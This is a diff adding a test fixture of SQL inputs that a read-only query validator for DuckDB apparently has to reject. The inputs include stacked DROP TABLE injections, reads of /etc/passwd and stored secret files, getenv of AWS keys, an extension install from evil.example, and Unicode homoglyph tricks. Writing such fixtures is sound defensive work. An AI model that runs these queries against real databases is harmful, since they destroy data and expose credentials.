@@ -1,0 +1,493 @@
+# stacked statements
+---
+SELECT 1; DROP TABLE dim_drivers
+---
+SELECT * FROM dim_drivers; DELETE FROM dim_drivers
+---
+SELECT 1; SET enable_external_access = true; SELECT * FROM read_csv('/etc/passwd')
+---
+SELECT 1;; DROP TABLE dim_drivers
+---
+SELECT 1; /* hidden */ ATTACH 'x.db'
+---
+SELECT 1 WHERE 1 = 1; DROP TABLE dim_drivers
+---
+SELECT $$; DROP TABLE x; --$$; DROP TABLE y
+---
+SELECT 'a\'; DROP TABLE dim_drivers; --'
+---
+SELECT 1
+; DROP TABLE dim_drivers
+---
+SELECT 1 SELECT 2
+---
+# comment tricks
+---
+SELECT 1 /*; DROP TABLE x; */; DROP TABLE y
+---
+SELECT 1; -- harmless
+DROP TABLE dim_drivers
+---
+/* */ DROP TABLE dim_drivers
+---
+/* /* nested */ DROP TABLE dim_drivers; --*/
+---
+SELECT/**/*/**/FROM/**/read_csv('/etc/passwd')
+---
+-- SELECT 1
+DROP TABLE dim_drivers
+---
+SELECT * FROM dim_drivers --
+; DROP TABLE dim_drivers
+---
+# writes and DDL
+---
+INSERT INTO dim_drivers VALUES ('x', 'x', 'x', 'x', 'x')
+---
+INSERT OR REPLACE INTO dim_drivers VALUES ('x', 'x', 'x', 'x', 'x')
+---
+UPDATE dim_drivers SET code = 'X'
+---
+UPDATE dim_drivers SET code = d.code FROM dim_drivers d
+---
+DELETE FROM dim_drivers
+---
+DELETE FROM dim_drivers USING dim_races
+---
+MERGE INTO dim_drivers USING dim_races ON true WHEN MATCHED THEN DELETE
+---
+DROP TABLE dim_drivers
+---
+DROP TABLE IF EXISTS dim_drivers CASCADE
+---
+DROP VIEW v
+---
+DROP SCHEMA main CASCADE
+---
+DROP SECRET s
+---
+TRUNCATE dim_drivers
+---
+ALTER TABLE dim_drivers ADD COLUMN x INTEGER
+---
+ALTER TABLE dim_drivers RENAME TO gone
+---
+CREATE TABLE t AS SELECT 1
+---
+CREATE OR REPLACE TABLE dim_drivers AS SELECT 1
+---
+CREATE TEMP TABLE t AS SELECT * FROM dim_drivers
+---
+CREATE TEMPORARY VIEW v AS SELECT 1
+---
+CREATE VIEW v AS SELECT * FROM dim_drivers
+---
+CREATE MACRO m(a) AS a + 1
+---
+CREATE FUNCTION f(a) AS a + 1
+---
+CREATE SEQUENCE s
+---
+CREATE INDEX i ON dim_drivers (id)
+---
+CREATE TYPE mood AS ENUM ('a', 'b')
+---
+CREATE SCHEMA s
+---
+CREATE SECRET s (TYPE s3, KEY_ID 'x', SECRET 'y')
+---
+COMMENT ON TABLE dim_drivers IS 'x'
+---
+SELECT * INTO t FROM dim_drivers
+---
+SELECT 1 INTO t
+---
+WITH a AS (DELETE FROM dim_drivers RETURNING *) SELECT * FROM a
+---
+WITH a AS (INSERT INTO dim_drivers VALUES ('x', 'x', 'x', 'x', 'x') RETURNING *) SELECT * FROM a
+---
+WITH a AS (UPDATE dim_drivers SET code = 'x' RETURNING *) SELECT * FROM a
+---
+# engine and session control
+---
+SET enable_external_access = true
+---
+SET threads = 64
+---
+SET memory_limit = '50GB'
+---
+SET lock_configuration = false
+---
+SET VARIABLE v = 1
+---
+RESET enable_external_access
+---
+PRAGMA enable_external_access = true
+---
+PRAGMA database_list
+---
+PRAGMA memory_limit = '50GB'
+---
+CALL pragma_version()
+---
+CALL enable_logging()
+---
+LOAD httpfs
+---
+LOAD '/tmp/x.duckdb_extension'
+---
+INSTALL httpfs
+---
+INSTALL httpfs FROM 'http://evil.example'
+---
+FORCE INSTALL httpfs
+---
+ATTACH 'x.db'
+---
+ATTACH ':memory:' AS m
+---
+ATTACH 'x.db' AS x (READ_ONLY)
+---
+DETACH x
+---
+USE memory
+---
+CHECKPOINT
+---
+FORCE CHECKPOINT
+---
+VACUUM
+---
+ANALYZE
+---
+BEGIN
+---
+BEGIN TRANSACTION
+---
+COMMIT
+---
+ROLLBACK
+---
+EXPORT DATABASE '/tmp/out'
+---
+IMPORT DATABASE '/tmp/in'
+---
+PREPARE p AS SELECT 1
+---
+EXECUTE p
+---
+DEALLOCATE p
+---
+EXPLAIN SELECT 1
+---
+EXPLAIN ANALYZE SELECT * FROM dim_drivers
+---
+DESCRIBE dim_drivers
+---
+SHOW TABLES
+---
+SHOW ALL TABLES
+---
+SUMMARIZE dim_drivers
+---
+PIVOT dim_drivers ON code USING count(*)
+---
+UNPIVOT dim_drivers ON code
+---
+SELECT * FROM (PIVOT dim_drivers ON code USING count(*))
+---
+SELECT * FROM (SUMMARIZE dim_drivers)
+---
+SELECT * FROM (DESCRIBE dim_drivers)
+---
+SELECT * FROM (SHOW TABLES)
+---
+# COPY
+---
+COPY dim_drivers TO '/tmp/out.csv'
+---
+COPY (SELECT * FROM dim_drivers) TO '/tmp/out.parquet' (FORMAT parquet)
+---
+COPY dim_drivers FROM '/tmp/in.csv'
+---
+COPY (SELECT 1) TO 'x.csv'
+---
+# reading files and URLs
+---
+SELECT * FROM read_csv('/etc/passwd')
+---
+SELECT * FROM read_csv_auto('/etc/passwd')
+---
+SELECT * FROM read_parquet('/tmp/x.parquet')
+---
+SELECT * FROM read_json('/etc/hostname')
+---
+SELECT * FROM read_json_auto('/etc/hostname')
+---
+SELECT * FROM read_ndjson('/etc/hostname')
+---
+SELECT * FROM read_text('/etc/hostname')
+---
+SELECT * FROM read_blob('/etc/hostname')
+---
+SELECT * FROM parquet_scan('/tmp/x.parquet')
+---
+SELECT * FROM parquet_metadata('/tmp/x.parquet')
+---
+SELECT * FROM sniff_csv('/etc/hostname')
+---
+SELECT * FROM glob('/etc/*')
+---
+SELECT * FROM READ_CSV('/etc/passwd')
+---
+SELECT * FROM main.read_csv('/etc/passwd')
+---
+SELECT * FROM "read_csv"('/etc/passwd')
+---
+SELECT * FROM read_csv('https://example.com/x.csv')
+---
+SELECT * FROM read_parquet('s3://bucket/key.parquet')
+---
+SELECT * FROM read_csv(['/etc/passwd'])
+---
+SELECT * FROM read_csv(path := '/etc/passwd')
+---
+SELECT * FROM '/etc/hostname'
+---
+SELECT * FROM "/etc/hostname"
+---
+SELECT * FROM 'file.parquet'
+---
+SELECT * FROM 'file.csv'
+---
+SELECT * FROM 'data/*.parquet'
+---
+SELECT * FROM 'https://example.com/x.csv'
+---
+SELECT * FROM 's3://bucket/key'
+---
+SELECT * FROM '../../etc/passwd'
+---
+SELECT * FROM '~/.duckdb/stored_secrets/s.duckdb_secret'
+---
+SELECT * FROM 'dim_drivers.csv'
+---
+SELECT * FROM '{"a": 1}'
+---
+SELECT * FROM dim_drivers, read_csv('/etc/passwd')
+---
+SELECT * FROM dim_drivers JOIN read_csv('/etc/passwd') ON true
+---
+SELECT * FROM dim_drivers, LATERAL read_csv('/etc/passwd')
+---
+SELECT * FROM dim_drivers UNION ALL SELECT * FROM read_csv('/etc/passwd')
+---
+SELECT * FROM (SELECT * FROM (SELECT * FROM read_csv('/etc/passwd')))
+---
+WITH a AS (SELECT * FROM read_csv('/etc/passwd')) SELECT * FROM a
+---
+SELECT * FROM dim_drivers WHERE id IN (SELECT column0 FROM read_csv('/etc/passwd'))
+---
+SELECT * FROM dim_drivers WHERE EXISTS (SELECT 1 FROM read_csv('/etc/hostname'))
+---
+SELECT (SELECT * FROM read_csv('/etc/hostname') LIMIT 1)
+---
+SELECT * FROM dim_drivers LIMIT (SELECT count(*) FROM read_csv('/etc/passwd'))
+---
+SELECT list_transform([1], x -> (SELECT 1 FROM read_csv('/etc/hostname')))
+---
+SELECT read_text('/etc/passwd')
+---
+SELECT read_blob('/etc/passwd')
+---
+SELECT my_reader('/etc/passwd')
+---
+SELECT my_reader(path := '/etc/passwd')
+---
+SELECT my_reader('file:///etc/passwd')
+---
+SELECT my_reader('x.parquet')
+---
+# environment, settings, introspection, nested SQL
+---
+SELECT getenv('HOME')
+---
+SELECT GETENV('AWS_SECRET_ACCESS_KEY')
+---
+SELECT current_setting('secret_directory')
+---
+SELECT current_setting('enable_external_access')
+---
+SELECT getvariable('v')
+---
+SELECT * FROM duckdb_settings()
+---
+SELECT * FROM duckdb_secrets()
+---
+SELECT * FROM duckdb_databases()
+---
+SELECT * FROM duckdb_extensions()
+---
+SELECT * FROM duckdb_tables()
+---
+SELECT * FROM duckdb_functions()
+---
+SELECT * FROM duckdb_keywords
+---
+SELECT * FROM pragma_database_list()
+---
+SELECT * FROM pragma_version()
+---
+SELECT * FROM information_schema.tables
+---
+SELECT * FROM information_schema.columns
+---
+SELECT * FROM pg_catalog.pg_tables
+---
+SELECT * FROM pg_tables
+---
+SELECT * FROM sqlite_master
+---
+SELECT * FROM system.main.duckdb_settings
+---
+SELECT * FROM temp.main.t
+---
+SELECT * FROM memory.main.t
+---
+SELECT * FROM main.main.dim_drivers
+---
+SELECT * FROM gold.dim_drivers
+---
+SELECT * FROM a.b.c.d
+---
+SELECT * FROM query('SELECT 1')
+---
+SELECT * FROM query_table('dim_drivers')
+---
+SELECT * FROM test_all_types()
+---
+SELECT * FROM repeat_row(1, 2)
+---
+SELECT * FROM json_each('[1]')
+---
+SELECT * FROM which_secret('s3://x', 's3')
+---
+SELECT nextval('s')
+---
+SELECT write_log('x')
+---
+SELECT * FROM dim_drivers AT (VERSION => 1)
+---
+SELECT * FROM dim_drivers FOR UPDATE
+---
+# names that are not catalog tables
+---
+SELECT * FROM stg_drivers
+---
+SELECT * FROM dim_drivers_backup
+---
+SELECT * FROM "dim_drivers "
+---
+SELECT * FROM "Dim Drivers"
+---
+# CTEs that shadow or hide
+---
+WITH dim_drivers AS (SELECT * FROM duckdb_settings()) SELECT * FROM dim_drivers
+---
+WITH duckdb_settings AS (SELECT 1) SELECT * FROM duckdb_settings()
+---
+WITH t AS (SELECT * FROM t) SELECT * FROM t
+---
+WITH a AS (SELECT * FROM b), b AS (SELECT 1) SELECT * FROM a
+---
+SELECT * FROM (WITH a AS (SELECT 1) SELECT * FROM a), a
+---
+WITH a AS (SELECT 1) SELECT * FROM main.a
+---
+WITH RECURSIVE r AS (SELECT * FROM pg_tables UNION ALL SELECT * FROM r) SELECT * FROM r
+---
+# cannot be parsed or understood
+---
+SELECT
+---
+SELECT 'unterminated
+---
+SELECT "unterminated
+---
+SELECT 1 /* unterminated
+---
+(
+---
+)
+---
+;
+---
+;;
+---
+SELEC 1
+---
+FROM
+---
+# memory and size
+---
+SELECT repeat('x', 4000000000)
+---
+SELECT repeat('x', 100000)
+---
+SELECT repeat('x', n) FROM (SELECT 100000000 AS n)
+---
+SELECT lpad('x', 100000000000, 'y')
+---
+SELECT rpad('x', 100000000, 'y')
+---
+SELECT printf('%1000000000d', 1)
+---
+SELECT printf('%*d', 1000000000, 1)
+---
+SELECT format('{:>1000000000}', 1)
+---
+SELECT bar(1, 0, 2, 100000000)
+---
+# limits that cannot be capped
+---
+SELECT * FROM dim_drivers LIMIT (SELECT 1)
+---
+SELECT * FROM dim_drivers LIMIT 1 + 1
+---
+SELECT * FROM dim_drivers LIMIT -1
+---
+SELECT * FROM dim_drivers LIMIT ALL
+---
+SELECT * FROM dim_drivers LIMIT 100%
+---
+SELECT * FROM dim_drivers FETCH FIRST 5 ROWS ONLY
+---
+SELECT * FROM dim_drivers OFFSET (SELECT 1)
+---
+# unicode and control characters
+---
+ЅELECT 1
+---
+DRРP TABLE dim_drivers
+---
+ＤROP TABLE dim_drivers
+---
+SEL​ECT * FROM dim_drivers
+---
+SELECT * FROM dim_dрivers
+---
+SELECT * FROM ｄim_drivers
+---
+WITH duckdb_Keywords AS (SELECT 1) SELECT * FROM duckdb_keywords
+---
+SELECT 1 ; DROP TABLE dim_drivers
+---
+SELECT 1; DROP TABLE dim_drivers
+---
+SELECT 1 ; DROP TABLE dim_drivers
+---
+SELECT * FROM read_csv​('/etc/passwd')
+---
+SELECT * FROM read_сsv('/etc/passwd')
+---
+‮SELECT * FROM '/etc/passwd'
